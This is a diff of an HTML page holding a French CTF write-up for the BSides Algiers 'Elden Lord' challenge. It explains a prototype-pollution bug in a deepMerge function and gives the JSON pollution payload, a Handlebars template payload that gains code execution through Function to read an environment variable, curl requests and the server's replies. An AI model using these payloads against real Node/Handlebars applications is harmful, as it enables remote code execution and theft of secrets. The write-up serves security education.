@@ -79,9 +79,10 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>Elden Lord: The Protectors of the Erdtree</h1>
-      <p class="article-deck">Prototype pollution via deepMerge sur /morgott/configure pour obtenir firstHalf, puis RCE Handlebars 4.7.8 (constructor → Function → process.env.RADAGON_FLAG) pour secondHalf.</p>
+      <p class="article-deck" data-lang-deck="fr">Prototype pollution via deepMerge sur /morgott/configure pour obtenir firstHalf, puis RCE Handlebars 4.7.8 (constructor → Function → process.env.RADAGON_FLAG) pour secondHalf.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>The provided application is a Node/Express server (server.js) with two routers. The first, Morgott (/morgott), exposes POST /morgott/configure, which takes a JSON &quot;tribute&quot; object and recursively merges it into throneConfig…</p>
       <div class="article-meta">
-        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>8 min read</span>
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>9 min read</span>
         <span class="meta-item">challenge by <strong>al coach</strong></span>
         <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
       </div>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#contexte-et-enonce">Contexte et énoncé</a></li><li><a href="#analyse-du-code">Analyse du code</a><ul class="toc-list"><li><a href="#1-deepmerge-et-prototype-pollution">1. deepMerge et prototype pollution</a></li><li><a href="#2-handlebars-478-et-lacces-aux-prototypes">2. Handlebars 4.7.8 et l&rsquo;accès aux prototypes</a></li><li><a href="#3-le-payload-de-pollution">3. Le payload de pollution</a></li></ul></li><li><a href="#exploitation">Exploitation</a><ul class="toc-list"><li><a href="#1-endpoint-live-l-omen-gate">1. Endpoint live : l&rsquo;« Omen Gate »</a></li><li><a href="#2-obtenir-la-premiere-moitie">2. Obtenir la première moitié</a></li><li><a href="#3-faire-parler-radagon-handlebars-rce">3. Faire parler Radagon (Handlebars RCE)</a></li><li><a href="#4-assemblage">4. Assemblage</a></li></ul></li><li><a href="#resolution-flag">Résolution / flag</a></li><li><a href="#pourquoi-ca-marche-lecons-debutant">Pourquoi ça marche / leçons débutant</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#deepmerge-laisse-passer-__proto__">deepMerge laisse passer __proto__</a></li><li><a href="#comment-handlebars-se-laisse-reactiver">Comment Handlebars se laisse réactiver</a></li><li><a href="#le-json-de-pollution">Le JSON de pollution</a></li><li><a href="#lomen-gate-en-conditions-reelles">L&rsquo;Omen Gate en conditions réelles</a></li><li><a href="#la-premiere-moitie-avec-morgott">La première moitié avec Morgott</a></li><li><a href="#faire-parler-radagon">Faire parler Radagon</a></li><li><a href="#assembler-le-nom-entier">Assembler le nom entier</a></li><li><a href="#le-script-complet">Le script complet</a></li><li><a href="#le-flag">Le flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-deepmerge-lets-__proto__-through">deepMerge lets __proto__ through</a></li><li><a href="#en-how-handlebars-can-be-re-enabled">How Handlebars can be re-enabled</a></li><li><a href="#en-the-pollution-json">The pollution JSON</a></li><li><a href="#en-the-omen-gate-in-the-real-deployment">The Omen Gate in the real deployment</a></li><li><a href="#en-the-first-half-from-morgott">The first half from Morgott</a></li><li><a href="#en-making-radagon-talk">Making Radagon talk</a></li><li><a href="#en-joining-the-whole-name">Joining the whole name</a></li><li><a href="#en-the-complete-script">The complete script</a></li><li><a href="#en-the-flag">The flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#contexte-et-enonce">Contexte et énoncé</a></li><li><a href="#analyse-du-code">Analyse du code</a><ul class="toc-list"><li><a href="#1-deepmerge-et-prototype-pollution">1. deepMerge et prototype pollution</a></li><li><a href="#2-handlebars-478-et-lacces-aux-prototypes">2. Handlebars 4.7.8 et l&rsquo;accès aux prototypes</a></li><li><a href="#3-le-payload-de-pollution">3. Le payload de pollution</a></li></ul></li><li><a href="#exploitation">Exploitation</a><ul class="toc-list"><li><a href="#1-endpoint-live-l-omen-gate">1. Endpoint live : l&rsquo;« Omen Gate »</a></li><li><a href="#2-obtenir-la-premiere-moitie">2. Obtenir la première moitié</a></li><li><a href="#3-faire-parler-radagon-handlebars-rce">3. Faire parler Radagon (Handlebars RCE)</a></li><li><a href="#4-assemblage">4. Assemblage</a></li></ul></li><li><a href="#resolution-flag">Résolution / flag</a></li><li><a href="#pourquoi-ca-marche-lecons-debutant">Pourquoi ça marche / leçons débutant</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#deepmerge-laisse-passer-__proto__">deepMerge laisse passer __proto__</a></li><li><a href="#comment-handlebars-se-laisse-reactiver">Comment Handlebars se laisse réactiver</a></li><li><a href="#le-json-de-pollution">Le JSON de pollution</a></li><li><a href="#lomen-gate-en-conditions-reelles">L&rsquo;Omen Gate en conditions réelles</a></li><li><a href="#la-premiere-moitie-avec-morgott">La première moitié avec Morgott</a></li><li><a href="#faire-parler-radagon">Faire parler Radagon</a></li><li><a href="#assembler-le-nom-entier">Assembler le nom entier</a></li><li><a href="#le-script-complet">Le script complet</a></li><li><a href="#le-flag">Le flag</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-deepmerge-lets-__proto__-through">deepMerge lets __proto__ through</a></li><li><a href="#en-how-handlebars-can-be-re-enabled">How Handlebars can be re-enabled</a></li><li><a href="#en-the-pollution-json">The pollution JSON</a></li><li><a href="#en-the-omen-gate-in-the-real-deployment">The Omen Gate in the real deployment</a></li><li><a href="#en-the-first-half-from-morgott">The first half from Morgott</a></li><li><a href="#en-making-radagon-talk">Making Radagon talk</a></li><li><a href="#en-joining-the-whole-name">Joining the whole name</a></li><li><a href="#en-the-complete-script">The complete script</a></li><li><a href="#en-the-flag">The flag</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,24 +111,15 @@
     <button class="flag-copy" type="button" data-copy="shellmates{y0u_4r3_th3_3ld3n_l0rd_54c21bdf2075}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <h2 id="contexte-et-enonce">Contexte et énoncé</h2>
+      <div class="article-body" data-lang-body="fr">
 <blockquote>
-<p>Two guardians bar the Erdtree: the Omen King, who takes any tribute without question,
-and the Elden Lord, who speaks only the rites he knows. Poison the one, and the other
-will speak a rite that was never his. The name is sundered in two halves. Make it whole.</p>
+<p><em>Two guardians bar the Erdtree: the Omen King, who takes any tribute without question, and the Elden Lord, who speaks only the rites he knows. Poison the one, and the other will speak a rite that was never his. The name is sundered in two halves. Make it whole.</em></p>
 </blockquote>
-<p><strong>Auteur :</strong> al coach<br>
-<strong>Service :</strong> https://web-elden-lord.challenges.bsides.shellmates.club<br>
-<strong>Fichier :</strong> <code>dist.zip</code> (serveur Express complet)</p>
-<p>L&rsquo;application fournie est un serveur Node/Express (<code>server.js</code>) avec deux routeurs :</p>
-<ul>
-<li><strong>Morgott</strong> (<code>/morgott</code>) : <code>POST /morgott/configure</code> accepte un objet JSON « tribute » et le fusionne récursivement dans <code>throneConfig</code> via <code>deepMerge()</code> ; <code>GET /morgott/sanctum</code> vérifie <code>gate.clearance &gt;= 5</code> et renvoie alors la <strong>première moitié</strong> du flag (<code>MORGOTT_FLAG</code>).</li>
-<li><strong>Radagon</strong> (<code>/radagon</code>) : <code>POST /radagon/pray</code> accepte un template <strong>Handlebars</strong> (<code>Handlebars.compile(prayer)</code>), le rend avec un contexte fixe <code>{name:'Tarnished', era:..., lord:'Radagon'}</code> et renvoie le résultat. Handlebars 4.7.8 bloque par défaut l&rsquo;accès aux propriétés/méthodes héritées (<code>__proto__</code>, <code>constructor</code>, &hellip;), mais cette protection est configurable via les options du runtime.</li>
-</ul>
-<p>Le but est de « <strong>poisonner</strong> » Morgott pour obtenir la première moitié, et d&rsquo;utiliser cette pollution de prototype pour que Radagon « parle un rite qui n&rsquo;était pas le sien » : exécuter du code Handlebars et lire la variable d&rsquo;environnement <code>RADAGON_FLAG</code> (seconde moitié). Le flag final est <code>shellmates{firstHalf_secondHalf}</code> (le serveur le dit lui-même : « speak thyself whole as <code>shellmates{first_second}</code> »).</p>
-<h2 id="analyse-du-code">Analyse du code</h2>
-<h3 id="1-deepmerge-et-prototype-pollution">1. <code>deepMerge</code> et prototype pollution</h3>
+<p><strong>Fichier :</strong> <code>dist.zip</code> (serveur Express complet)</p>
+<p>L&rsquo;application fournie est un serveur Node/Express (<code>server.js</code>) avec deux routeurs. Le premier, <strong>Morgott</strong> (<code>/morgott</code>), expose <code>POST /morgott/configure</code>, qui accepte un objet JSON « tribute » et le fusionne récursivement dans <code>throneConfig</code> via <code>deepMerge()</code>. Son <code>GET /morgott/sanctum</code> vérifie <code>gate.clearance &gt;= 5</code> et renvoie alors la première moitié du flag (<code>MORGOTT_FLAG</code>). Le second, <strong>Radagon</strong> (<code>/radagon</code>), expose <code>POST /radagon/pray</code>, qui accepte un template <strong>Handlebars</strong> (<code>Handlebars.compile(prayer)</code>), le rend avec un contexte fixe <code>{name:'Tarnished', era:..., lord:'Radagon'}</code> et renvoie le résultat. Handlebars 4.7.8 bloque par défaut l&rsquo;accès aux propriétés et méthodes héritées (<code>__proto__</code>, <code>constructor</code>, &hellip;), mais cette protection est configurable via les options passées au runtime.</p>
+<p>Le but est de « <strong>poisonner</strong> » Morgott pour obtenir la première moitié, puis d&rsquo;utiliser cette pollution de prototype pour que Radagon « parle un rite qui n&rsquo;était pas le sien » : exécuter du code Handlebars et lire la variable d&rsquo;environnement <code>RADAGON_FLAG</code> (seconde moitié). Le flag final est <code>shellmates{firstHalf_secondHalf}</code>, comme le serveur l&rsquo;indique lui-même : « speak thyself whole as <code>shellmates{first_second}</code> ».</p>
+<h2 id="deepmerge-laisse-passer-__proto__"><code>deepMerge</code> laisse passer <code>__proto__</code></h2>
+<p>La fonction de fusion utilisée par Morgott est celle-ci :</p>
 <div class="code-block" data-lang="js"><div class="code-head"><span class="code-lang">js</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kd">function</span><span class="w"> </span><span class="nx">deepMerge</span><span class="p">(</span><span class="nx">target</span><span class="p">,</span><span class="w"> </span><span class="nx">source</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
 <span class="w">  </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="kd">const</span><span class="w"> </span><span class="nx">key</span><span class="w"> </span><span class="ow">in</span><span class="w"> </span><span class="nx">source</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
 <span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="nx">source</span><span class="p">[</span><span class="nx">key</span><span class="p">]</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="ow">typeof</span><span class="w"> </span><span class="nx">source</span><span class="p">[</span><span class="nx">key</span><span class="p">]</span><span class="w"> </span><span class="o">===</span><span class="w"> </span><span class="s1">&#39;object&#39;</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="o">!</span><span class="nb">Array</span><span class="p">.</span><span class="nx">isArray</span><span class="p">(</span><span class="nx">source</span><span class="p">[</span><span class="nx">key</span><span class="p">]))</span><span class="w"> </span><span class="p">{</span>
@@ -140,17 +131,12 @@ will speak a rite that was never his. The name is sundered in two halves. Make i
 <span class="w">  </span><span class="p">}</span>
 <span class="w">  </span><span class="k">return</span><span class="w"> </span><span class="nx">target</span><span class="p">;</span>
 <span class="p">}</span></code></pre></div>
-<p>Aucune protection contre <code>__proto__</code> ni <code>constructor.prototype</code>. Avec <code>express.json</code>, <code>JSON.parse('{"__proto__": {...}}')</code> crée une propriété propre <code>__proto__</code> (JSON.parse ne déclenche pas le setter), et la boucle <code>for...in</code> de <code>deepMerge</code> va descendre dedans :</p>
-<ul>
-<li><code>target</code> est <code>throneConfig</code>, un objet ordinaire ;</li>
-<li><code>target["__proto__"]</code> renvoie <code>Object.prototype</code> ;</li>
-<li><code>deepMerge(Object.prototype, source["__proto__"])</code> écrit donc directement des propriétés énumérables sur <code>Object.prototype</code>.</li>
-</ul>
-<p>De plus, <code>GET /morgott/sanctum</code> fait :</p>
+<p>Rien ne filtre <code>__proto__</code> ni <code>constructor.prototype</code>. Avec <code>express.json</code>, <code>JSON.parse('{"__proto__": {...}}')</code> crée une propriété propre <code>__proto__</code> (JSON.parse ne déclenche pas le setter), et la boucle <code>for...in</code> de <code>deepMerge</code> descend dedans. Concrètement, <code>target</code> est <code>throneConfig</code>, un objet ordinaire ; <code>target["__proto__"]</code> renvoie <code>Object.prototype</code> ; puis <code>deepMerge(Object.prototype, source["__proto__"])</code> écrit donc directement des propriétés énumérables sur <code>Object.prototype</code>.</p>
+<p>De l&rsquo;autre côté, <code>GET /morgott/sanctum</code> fait :</p>
 <div class="code-block" data-lang="js"><div class="code-head"><span class="code-lang">js</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kd">const</span><span class="w"> </span><span class="nx">gate</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{};</span>
 <span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="nx">gate</span><span class="p">.</span><span class="nx">clearance</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mf">5</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="nx">firstHalf</span><span class="o">:</span><span class="w"> </span><span class="nx">process</span><span class="p">.</span><span class="nx">env</span><span class="p">.</span><span class="nx">MORGOTT_FLAG</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="p">}</span></code></pre></div>
-<p><code>gate</code> est un objet vide, mais il hérite d&rsquo;<code>Object.prototype</code>. Si on a pollué <code>Object.prototype.clearance = 5</code>, la condition devient vraie et Morgott livre la première moitié sans aucune autre condition.</p>
-<h3 id="2-handlebars-478-et-lacces-aux-prototypes">2. Handlebars 4.7.8 et l&rsquo;accès aux prototypes</h3>
+<p><code>gate</code> est un objet vide, mais il hérite d&rsquo;<code>Object.prototype</code>. Si l&rsquo;on a pollué <code>Object.prototype.clearance = 5</code>, la condition devient vraie et Morgott livre la première moitié sans autre vérification.</p>
+<h2 id="comment-handlebars-se-laisse-reactiver">Comment Handlebars se laisse réactiver</h2>
 <p>Le runtime Handlebars contient <code>internal/proto-access.js</code> :</p>
 <div class="code-block" data-lang="js"><div class="code-head"><span class="code-lang">js</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kd">function</span><span class="w"> </span><span class="nx">createProtoAccessControl</span><span class="p">(</span><span class="nx">runtimeOptions</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
 <span class="w">  </span><span class="p">...</span>
@@ -165,13 +151,14 @@ will speak a rite that was never his. The name is sundered in two halves. Make i
 <span class="w">    </span><span class="p">}</span>
 <span class="w">  </span><span class="p">};</span>
 <span class="p">}</span></code></pre></div>
-<p>Quand <code>template(context)</code> est appelé sans second argument, <code>options</code> vaut <code>{}</code> et hérite d&rsquo;<code>Object.prototype</code>. Si on a pollué <code>Object.prototype</code> avec :</p>
-<div class="code-block" data-lang="js"><div class="code-head"><span class="code-lang">js</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nx">allowProtoPropertiesByDefault</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span>
-<span class="nx">allowProtoMethodsByDefault</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span>
-<span class="nx">allowedProtoMethods</span><span class="o">:</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="kr">constructor</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="p">}</span>
+<p>Quand <code>template(context)</code> est appelé sans second argument, <code>options</code> vaut <code>{}</code> et hérite d&rsquo;<code>Object.prototype</code>. Si l&rsquo;on a pollué <code>Object.prototype</code> avec :</p>
+<div class="code-block" data-lang="js"><div class="code-head"><span class="code-lang">js</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nx">allowProtoPropertiesByDefault</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="nx">allowProtoMethodsByDefault</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span>
+<span class="nx">allowedProtoMethods</span><span class="o">:</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="kr">constructor</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="p">,</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="p">},</span>
 <span class="nx">allowedProtoProperties</span><span class="o">:</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">__proto__</span><span class="o">:</span><span class="w"> </span><span class="kc">true</span><span class="w"> </span><span class="p">}</span></code></pre></div>
-<p>alors <code>runtimeOptions.allowProtoPropertiesByDefault</code> et <code>allowProtoMethodsByDefault</code> valent <code>true</code>, et <code>allowedProtoMethods.constructor</code> ré-autorise explicitement <code>constructor</code> (qui est explicitement refusé par défaut dans <code>defaultMethodWhiteList</code>). La protection « anti-accès aux prototypes » tombe, ce qui rouvre le gadget Handlebars classique.</p>
-<h3 id="3-le-payload-de-pollution">3. Le payload de pollution</h3>
+<p>alors <code>runtimeOptions.allowProtoPropertiesByDefault</code> et <code>allowProtoMethodsByDefault</code> valent <code>true</code>, et <code>allowedProtoMethods.constructor</code> ré-autorise explicitement <code>constructor</code> (qui est refusé par défaut dans <code>defaultMethodWhiteList</code>). La protection « anti-accès aux prototypes » tombe, ce qui rouvre le gadget Handlebars classique.</p>
+<h2 id="le-json-de-pollution">Le JSON de pollution</h2>
+<p>Voici le corps envoyé :</p>
 <div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span>
 <span class="w">  </span><span class="nt">&quot;__proto__&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
 <span class="w">    </span><span class="nt">&quot;clearance&quot;</span><span class="p">:</span><span class="w"> </span><span class="mi">5</span><span class="p">,</span>
@@ -186,26 +173,25 @@ will speak a rite that was never his. The name is sundered in two halves. Make i
 <span class="w">    </span><span class="nt">&quot;allowedProtoProperties&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nt">&quot;__proto__&quot;</span><span class="p">:</span><span class="w"> </span><span class="kc">true</span><span class="w"> </span><span class="p">}</span>
 <span class="w">  </span><span class="p">}</span>
 <span class="p">}</span></code></pre></div>
-<p>Détail amusant : <code>deepMerge</code> va ensuite parcourir les propriétés héritées de l&rsquo;objet <code>source</code> (car <code>Object.prototype</code> vient d&rsquo;être pollué) et, pour les propriétés objet (<code>allowedProtoMethods</code>, etc.), se retrouver à fusionner un objet avec lui-même via sa propriété héritée, provoquant une <code>RangeError: Maximum call stack size exceeded</code> et une réponse <strong>500</strong>. Peu importe : la pollution de <code>Object.prototype</code> a déjà eu lieu dans le processus Express avant l&rsquo;erreur, et elle persiste pour les requêtes suivantes (même instance).</p>
-<h2 id="exploitation">Exploitation</h2>
-<h3 id="1-endpoint-live-l-omen-gate">1. Endpoint live : l&rsquo;« Omen Gate »</h3>
-<p>Sur le déploiement live, l&rsquo;application Protectors n&rsquo;est pas servie directement à la racine : chaque joueur obtient sa propre instance derrière un préfixe secret géré par le proxy <code>EldenPortalProxy</code>. Le code du proxy se trouve dans <code>/srv/proxy_source.zip</code> du pod Messmer (lisible grâce au SSTI de Messmer) et montre :</p>
+<p>Détail amusant : <code>deepMerge</code> va ensuite parcourir les propriétés héritées de l&rsquo;objet <code>source</code> (car <code>Object.prototype</code> vient d&rsquo;être pollué) et, pour les propriétés objet (<code>allowedProtoMethods</code>, etc.), se retrouver à fusionner un objet avec lui-même via sa propriété héritée, provoquant une <code>RangeError: Maximum call stack size exceeded</code> et une réponse <strong>500</strong>. Peu importe : la pollution d&rsquo;<code>Object.prototype</code> a déjà eu lieu dans le processus Express avant l&rsquo;erreur, et elle persiste pour les requêtes suivantes tant que l&rsquo;instance reste en vie.</p>
+<h2 id="lomen-gate-en-conditions-reelles">L&rsquo;Omen Gate en conditions réelles</h2>
+<p>Sur le déploiement live, l&rsquo;application Protectors n&rsquo;est pas servie directement à la racine : chaque joueur obtient sa propre instance derrière un préfixe secret géré par le proxy <code>EldenPortalProxy</code>. Le code du proxy se trouve dans <code>/srv/proxy_source.zip</code> du pod Messmer (lisible grâce au SSTI de Messmer) et montre que :</p>
 <ul>
-<li><code>POST /omen-gate/raise</code> est transmis à la première dimension (Forge) qui crée une instance par joueur et renvoie un JSON de la forme :</li>
+<li><code>POST /omen-gate/raise</code> est transmis à la première dimension (Forge), qui crée une instance par joueur et renvoie un JSON de la forme :</li>
 </ul>
 <div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span><span class="nt">&quot;speaker&quot;</span><span class="p">:</span><span class="s2">&quot;The Omen Gate&quot;</span><span class="p">,</span>
 <span class="w"> </span><span class="nt">&quot;message&quot;</span><span class="p">:</span><span class="s2">&quot;The gate groans open. A warded hall has been raised for thee alone — step through before it crumbles.&quot;</span><span class="p">,</span>
 <span class="w"> </span><span class="nt">&quot;path&quot;</span><span class="p">:</span><span class="s2">&quot;/omen-gate-2cb9128789f135884791b219/&quot;</span><span class="p">,</span><span class="nt">&quot;ready&quot;</span><span class="p">:</span><span class="kc">true</span><span class="p">,</span><span class="nt">&quot;expiresIn&quot;</span><span class="p">:</span><span class="mi">1800</span><span class="p">}</span></code></pre></div>
 <ul>
-<li>les requêtes <code>/omen-gate-&lt;ward&gt;/...</code> sont résolues par le proxy via <code>GET /api/omen-gate/resolve?ward=&lt;ward&gt;</code> puis reverse-proxyées vers le pod du joueur, <strong>après suppression du préfixe</strong> : <code>/omen-gate-&lt;ward&gt;/morgott/configure</code> arrive sur le pod sous <code>/morgott/configure</code>.</li>
+<li>les requêtes <code>/omen-gate-&lt;ward&gt;/...</code> sont résolues par le proxy via <code>GET /api/omen-gate/resolve?ward=&lt;ward&gt;</code> puis reverse-proxyées vers le pod du joueur, après suppression du préfixe : <code>/omen-gate-&lt;ward&gt;/morgott/configure</code> arrive ainsi sur le pod sous <code>/morgott/configure</code>.</li>
 </ul>
 <p>On peut donc appeler directement :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>POST https://web-elden-lord.challenges.bsides.shellmates.club/omen-gate/raise
 GET  https://.../omen-gate-&lt;ward&gt;/morgott
 POST https://.../omen-gate-&lt;ward&gt;/morgott/configure
 ...</code></pre></div>
-<h3 id="2-obtenir-la-premiere-moitie">2. Obtenir la première moitié</h3>
-<p>On envoie le JSON de pollution sur <code>POST &lt;gate&gt;/morgott/configure</code> (réponse 500 attendue), puis :</p>
+<h2 id="la-premiere-moitie-avec-morgott">La première moitié avec Morgott</h2>
+<p>On envoie le JSON de pollution sur <code>POST &lt;gate&gt;/morgott/configure</code> ; une réponse 500 est attendue. Puis :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>curl<span class="w"> </span>-s<span class="w"> </span>https://.../omen-gate-&lt;ward&gt;/morgott/sanctum</code></pre></div>
 <p>Réponse réelle :</p>
 <div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span>
@@ -215,7 +201,7 @@ POST https://.../omen-gate-&lt;ward&gt;/morgott/configure
 <span class="w">  </span><span class="nt">&quot;note&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;This is one half of a single flag. Seek the other half from Radagon.&quot;</span>
 <span class="p">}</span></code></pre></div>
 <p>Première moitié : <code>y0u_4r3_th3</code>.</p>
-<h3 id="3-faire-parler-radagon-handlebars-rce">3. Faire parler Radagon (Handlebars RCE)</h3>
+<h2 id="faire-parler-radagon">Faire parler Radagon</h2>
 <p>Avec la pollution toujours active, on envoie sur <code>POST &lt;gate&gt;/radagon/pray</code> le payload Handlebars classique :</p>
 <div class="code-block" data-lang="handlebars"><div class="code-head"><span class="code-lang">handlebars</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="cp">{{</span><span class="m m-Attribute">#with</span> <span class="s2">&quot;s&quot;</span> <span class="nv">as</span> <span class="err">|</span><span class="nv">string</span><span class="err">|</span><span class="cp">}}</span>
 <span class="x">  </span><span class="cp">{{</span><span class="m m-Attribute">#with</span> <span class="s2">&quot;e&quot;</span><span class="cp">}}</span>
@@ -236,44 +222,422 @@ POST https://.../omen-gate-&lt;ward&gt;/morgott/configure
 <span class="x">    </span><span class="cp">{{</span><span class="m m-Attribute">/with</span><span class="cp">}}</span>
 <span class="x">  </span><span class="cp">{{</span><span class="m m-Attribute">/with</span><span class="cp">}}</span>
 <span class="cp">{{</span><span class="m m-Attribute">/with</span><span class="cp">}}</span></code></pre></div>
-<p>Comment ça marche :</p>
-<ul>
-<li>dans <code>{{#with "s" as |string|}}</code>, <code>string</code> est la chaîne <code>"s"</code> ; <code>string.sub</code> récupère <code>String.prototype.sub</code> (fonction) grâce à l&rsquo;accès aux méthodes héritées réactivé ;</li>
-<li><code>(lookup string.sub "constructor")</code> récupère <code>Function</code> (le constructeur de <code>string.sub</code>) ;</li>
-<li><code>string.split</code> / <code>string.sub</code> désignent des fonctions de <code>String.prototype</code> ; <code>conslist</code> sert de tableau de travail ;</li>
-<li>on pousse dans <code>conslist</code> le constructeur <code>Function</code> puis le code <code>"return process.env.RADAGON_FLAG"</code>, et on applique <code>string.sub.apply 0 codelist</code> pour appeler <code>Function("return process.env.RADAGON_FLAG")</code> ;</li>
-<li>l&rsquo;exécution renvoie la valeur de <code>RADAGON_FLAG</code>, que <code>{{this}}</code> affiche.</li>
-</ul>
+<p>Le mécanisme est le suivant : dans <code>{{#with "s" as |string|}}</code>, <code>string</code> est la chaîne <code>"s"</code> et <code>string.sub</code> récupère <code>String.prototype.sub</code> (une fonction) grâce à l&rsquo;accès aux méthodes héritées réactivé ; <code>(lookup string.sub "constructor")</code> récupère <code>Function</code>, le constructeur de <code>string.sub</code> ; <code>string.split</code> et <code>string.sub</code> désignent des fonctions de <code>String.prototype</code>, tandis que <code>conslist</code> sert de tableau de travail. On pousse dans <code>conslist</code> le constructeur <code>Function</code> puis le code <code>"return process.env.RADAGON_FLAG"</code>, et on applique <code>string.sub.apply 0 codelist</code> pour appeler <code>Function("return process.env.RADAGON_FLAG")</code>. L&rsquo;exécution renvoie la valeur de <code>RADAGON_FLAG</code>, que <code>{{this}}</code> affiche.</p>
 <p>Réponse réelle (le bruit correspond aux valeurs intermédiaires du template) :</p>
 <div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span>
 <span class="w">  </span><span class="nt">&quot;speaker&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;Radagon&quot;</span><span class="p">,</span>
 <span class="w">  </span><span class="nt">&quot;response&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;      e\n      2\n      [object Object]\n        function Function() { [native code] }\n        2\n        [object Object]\n            3ld3n_l0rd_54c21bdf2075\n&quot;</span>
 <span class="p">}</span></code></pre></div>
 <p>Seconde moitié : <code>3ld3n_l0rd_54c21bdf2075</code>.</p>
-<h3 id="4-assemblage">4. Assemblage</h3>
-<p>Le message de Morgott indique explicitement le format : <code>shellmates{first_second}</code>, c&rsquo;est-à-dire <code>shellmates{</code> + <code>firstHalf</code> + <code>_</code> + <code>secondHalf</code> + <code>}</code> :</p>
+<h2 id="assembler-le-nom-entier">Assembler le nom entier</h2>
+<p>Le message de Morgott donne explicitement le format : <code>shellmates{first_second}</code>, c&rsquo;est-à-dire <code>shellmates{</code> + <code>firstHalf</code> + <code>_</code> + <code>secondHalf</code> + <code>}</code> :</p>
